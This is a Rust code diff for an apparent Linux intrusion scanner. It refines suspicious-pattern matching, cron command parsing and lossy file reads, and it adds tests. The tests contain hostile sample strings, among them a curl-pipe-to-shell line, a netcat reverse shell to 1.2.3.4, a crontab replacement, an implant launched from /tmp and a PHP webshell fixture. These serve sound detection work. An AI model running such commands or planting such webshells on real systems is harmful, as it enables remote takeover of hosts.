@@ -107,14 +107,165 @@ pub fn suspicious_matches(text: &str) -> Vec<&'static str> {
     let lowered = text.to_lowercase();
     let mut reasons: Vec<&'static str> = SUSPICIOUS_PATTERNS
         .iter()
-        .filter(|(needle, _)| lowered.contains(needle))
+        .filter(|(needle, _)| contains_token(&lowered, needle))
         .map(|(_, why)| *why)
         .collect();
 
-    reasons.dedup();
     reasons.sort_unstable();
     reasons.dedup();
     reasons
+}
+
+/// Characters that continue a word for boundary purposes.
+fn is_word_char(c: char) -> bool {
+    c.is_ascii_alphanumeric() || matches!(c, '_' | '-' | '.')
+}
+
+/// True when `needle` occurs in `hay` as a whole token rather than inside a
+/// longer word.
+///
+/// A needle that starts with a word character must not be preceded by one,
+/// and a needle that ends with a word character must not be followed by one.
+/// So `nc -e` does not match `rsync -e ssh`, `sh -i` does not match
+/// `ssh -i key`, `| sh` does not match `| sha256sum`, `rm()` does not match
+/// `confirm()`, and `crontab -` does not match `crontab -l`.
+///
+/// # Examples
+///
+/// ```
+/// use linux_defender::core::scan::contains_token;
+///
+/// assert!(contains_token("x | sh", "| sh"));
+/// assert!(!contains_token("x | sha256sum", "| sh"));
+/// assert!(!contains_token("rsync -e ssh a b", "nc -e"));
+/// ```
+pub fn contains_token(hay: &str, needle: &str) -> bool {
+    let Some(first) = needle.chars().next() else {
+        return false;
+    };
+    let last = needle.chars().last().unwrap_or(first);
+    let check_before = is_word_char(first);
+    let check_after = is_word_char(last);
+    hay.match_indices(needle).any(|(idx, _)| {
+        let before_ok = !check_before || !hay[..idx].chars().next_back().is_some_and(is_word_char);
+        let after_ok = !check_after
+            || !hay[idx + needle.len()..]
+                .chars()
+                .next()
+                .is_some_and(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-');
+        before_ok && after_ok
+    })
+}
+
+/// Tokens of a shell command line with redirections removed.
+///
+/// `> /tmp/log`, `2>/tmp/err`, `>>out`, `< in` and `&>x` are dropped together
+/// with their targets, since writing a log under `/tmp` is not executing
+/// anything from there.
+pub fn tokens_without_redirects(text: &str) -> Vec<&str> {
+    let mut out = Vec::new();
+    let mut skip_next = false;
+    for tok in text.split_whitespace() {
+        if skip_next {
+            skip_next = false;
+            continue;
+        }
+        let stripped = tok.trim_start_matches(|c: char| c.is_ascii_digit() || c == '&');
+        if stripped.starts_with('>') || stripped.starts_with('<') {
+            // Bare operator: the target is the next token.
+            if stripped.trim_start_matches(['>', '<', '&', '|']).is_empty() {
+                skip_next = true;
+            }
+            continue;
+        }
+        out.push(tok);
+    }
+    out
+}
+
+/// The words a cron or shell line actually executes.
+///
+/// The line is split into commands on `;`, `|`, `&`, `(`, `)` and backticks.
+/// In each command, cron schedule fields (`*/5`, `0`, `@reboot`), environment
+/// assignments and wrappers (`sudo`, `nohup`, `exec`, `env`, `setsid`, `nice`)
+/// are skipped; the first remaining token is the command. When that token is
+/// an account name (`is_user`, for `/etc/crontab` and `/etc/cron.d` lines that
+/// carry a user field) the token after it is the command instead.
+pub fn command_words<'a>(line: &'a str, is_user: &dyn Fn(&str) -> bool) -> Vec<&'a str> {
+    const WRAPPERS: &[&str] = &[
+        "sudo", "nohup", "exec", "env", "setsid", "nice", "ionice", "command", "builtin", "time",
+    ];
+    let is_schedule = |t: &str| {
+        t.starts_with('@')
+            || (!t.is_empty()
+                && t.chars()
+                    .all(|c| c.is_ascii_digit() || matches!(c, '*' | '/' | ',' | '-')))
+    };
+    let is_assignment = |t: &str| {
+        t.split_once('=').is_some_and(|(k, _)| {
+            !k.is_empty() && k.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+        })
+    };
+    let mut words = Vec::new();
+    for segment in line.split([';', '|', '&', '(', ')', '`']) {
+        let toks = tokens_without_redirects(segment);
+        let mut iter = toks
+            .into_iter()
+            .map(|t| t.trim_matches(|c| c == '\'' || c == '"'))
+            .skip_while(|t| is_schedule(t) || is_assignment(t) || WRAPPERS.contains(t))
+            .peekable();
+        if let Some(first) = iter.next() {
+            if is_user(first)
+                && let Some(next) = iter.next()
+            {
+                words.push(next);
+            } else {
+                words.push(first);
+            }
+        }
+    }
+    words
+}
+
+/// True when `path` is under one of [`VOLATILE_EXEC_DIRS`].
+fn in_volatile_dir(path: &str) -> bool {
+    VOLATILE_EXEC_DIRS.iter().any(|d| path.starts_with(d))
+}
+
+/// True when a word `line` executes lives under a volatile directory.
+pub fn executes_from_volatile_dir(line: &str, is_user: &dyn Fn(&str) -> bool) -> bool {
+    command_words(line, is_user)
+        .iter()
+        .any(|w| in_volatile_dir(w))
+}
+
+/// True when `line` mentions a volatile directory outside a redirection, for
+/// example as an argument (`wget -O /tmp/x`). Weaker than
+/// [`executes_from_volatile_dir`].
+pub fn mentions_volatile_dir(line: &str) -> bool {
+    tokens_without_redirects(line)
+        .iter()
+        .any(|t| VOLATILE_EXEC_DIRS.iter().any(|d| t.contains(d)))
+}
+
+/// True when a word `line` executes is a hidden file (`/usr/lib/.helper`).
+/// Option values (`--defaults-file=/root/.my.cnf`) and arguments are ignored.
+pub fn executes_hidden_path(line: &str, is_user: &dyn Fn(&str) -> bool) -> bool {
+    command_words(line, is_user).iter().any(|w| {
+        w.contains('/')
+            && w.rsplit('/')
+                .next()
+                .is_some_and(|b| b.starts_with('.') && b != "." && b != "..")
+    })
+}
+
+/// Account-name predicate backed by `/etc/passwd`, read once per call site.
+pub fn passwd_user_predicate() -> impl Fn(&str) -> bool {
+    let users: std::collections::HashSet<String> = crate::core::collect_users()
+        .unwrap_or_default()
+        .into_iter()
+        .collect();
+    move |name: &str| users.contains(name)
 }
 
 /// Reasons that are common in legitimate config and so are never, on their
@@ -137,6 +288,8 @@ pub const WEAK_REASONS: &[&str] = &[
     "background execution detached from terminal",
     "make-executable (stage two of a dropper)",
     "execution from a home directory",
+    "references untrusted directory (argument)",
+    "references a hidden path (argument)",
 ];
 
 /// True when `reason` is strong enough to justify automatic removal.
@@ -433,6 +586,44 @@ pub fn report_variable(
     count
 }
 
+/// Read up to [`MAX_SCAN_READ`] bytes of `path` as text, replacing invalid
+/// UTF-8 instead of giving up.
+///
+/// Use this for anything an attacker can write. One latin-1 byte in a
+/// webshell banner or an authorized_keys comment must not make the scanner
+/// skip the file while PHP or sshd happily read it.
+pub fn read_text_lossy(path: &Path) -> Option<String> {
+    read_regular_file(path, MAX_SCAN_READ)
+        .ok()
+        .map(|b| String::from_utf8_lossy(&b).into_owned())
+}
+
+/// Read the last `max` bytes of a log file as lossy text, starting at a line
+/// boundary. Logs grow without limit and attackers can inject any byte into
+/// them (user names, URLs), so a full strict-UTF-8 read is both slow and
+/// easy to blind.
+pub fn read_log_tail(path: &Path, max: u64) -> std::io::Result<String> {
+    use std::io::{Read, Seek, SeekFrom};
+    let (mut file, meta) = open_nonblocking(path)?;
+    if !meta.file_type().is_file() {
+        return Err(std::io::Error::new(
+            std::io::ErrorKind::InvalidInput,
+            format!("{} is not a regular file", path.display()),
+        ));
+    }
+    let start = meta.len().saturating_sub(max);
+    file.seek(SeekFrom::Start(start))?;
+    let mut buf = Vec::new();
+    file.take(max).read_to_end(&mut buf)?;
+    let mut text = String::from_utf8_lossy(&buf).into_owned();
+    if start > 0
+        && let Some(nl) = text.find('\n')
+    {
+        text.drain(..=nl);
+    }
+    Ok(text)
+}
+
 /// Read a single file as text, treating "missing" and "unreadable" alike.
 pub fn read_text_file(path: &Path) -> Option<String> {
     String::from_utf8(read_regular_file(path, MAX_SCAN_READ).ok()?).ok()
@@ -450,6 +641,57 @@ mod tests {
         assert!(!invokes_netcat("rsync -a /srv /backup"));
         assert!(!invokes_netcat("sync -f /"));
         assert!(!invokes_netcat("/usr/bin/rpcinfo"));
+    }
+
+    #[test]
+    fn patterns_need_whole_tokens() {
+        let none = |s: &str| suspicious_matches(s).is_empty();
+        assert!(
+            none("0 3 * * * rsync -e ssh -a /srv backup:/srv"),
+            "rsync -e is not nc -e"
+        );
+        assert!(
+            none("0 3 * * * ssh -i /root/.ssh/k backup true"),
+            "ssh -i is not sh -i"
+        );
+        assert!(none("sha256sum /etc/passwd | sha256sum"));
+        assert!(none("0 0 * * * ls | shuf -n1"));
+        assert!(none("crontab -l > /root/cron.bak"));
+        assert!(none("confirm() { read x; }"));
+        assert!(none("pkill() { :; }"));
+        assert!(none("cat now.txt"));
+        assert!(!none("curl http://x | sh"));
+        assert!(!none("crontab - < /tmp/x"));
+        assert!(!none("nc -e /bin/sh 1.2.3.4 9"));
+        assert!(!none("rm() { echo no; }"));
+    }
+
+    #[test]
+    fn command_words_skip_schedule_wrappers_users_and_redirects() {
+        let user = |s: &str| s == "root";
+        assert_eq!(
+            command_words("*/5 * * * * root /usr/bin/backup > /tmp/b.log 2>&1", &user),
+            vec!["/usr/bin/backup"]
+        );
+        assert!(!executes_from_volatile_dir(
+            "0 2 * * * /usr/bin/x > /tmp/log 2>/tmp/err",
+            &user
+        ));
+        assert!(executes_from_volatile_dir(
+            "@reboot nohup /tmp/.x/implant &",
+            &user
+        ));
+        assert!(executes_from_volatile_dir(
+            "* * * * * root /dev/shm/run",
+            &user
+        ));
+        assert!(!executes_hidden_path(
+            "0 1 * * * root mysqldump --defaults-file=/root/.my.cnf db > /var/backups/db.sql",
+            &user
+        ));
+        assert!(executes_hidden_path("* * * * * /usr/lib/.helper", &user));
+        assert!(mentions_volatile_dir("wget http://x -O /tmp/s"));
+        assert!(!mentions_volatile_dir("/usr/bin/x >> /tmp/log"));
     }
 
     #[test]
@@ -479,6 +721,25 @@ mod tests {
         assert!(read_regular_file(&fifo, 1024).is_err());
         assert!(read_text_file(&fifo).is_none());
         assert!(read_regular_file(dir.path(), 1024).is_err());
+    }
+
+    #[test]
+    fn lossy_reads_keep_files_with_bad_bytes() {
+        let dir = tempfile::TempDir::new().unwrap();
+        let f = dir.path().join("shell.php");
+        fs::write(&f, b"<?php /* c99shell \xe9 */ system($_GET['c']); ?>").unwrap();
+        assert!(read_text_file(&f).is_none());
+        assert!(read_text_lossy(&f).unwrap().contains("system($_GET"));
+    }
+
+    #[test]
+    fn log_tail_starts_on_a_line_boundary() {
+        let dir = tempfile::TempDir::new().unwrap();
+        let f = dir.path().join("auth.log");
+        fs::write(&f, b"first line\nsecond \xff line\nthird line\n").unwrap();
+        let t = read_log_tail(&f, 20).unwrap();
+        assert!(t.starts_with("third") || t.starts_with("second"), "{t:?}");
+        assert!(read_log_tail(&f, 1_000).unwrap().contains("first line"));
     }
 
     #[test]
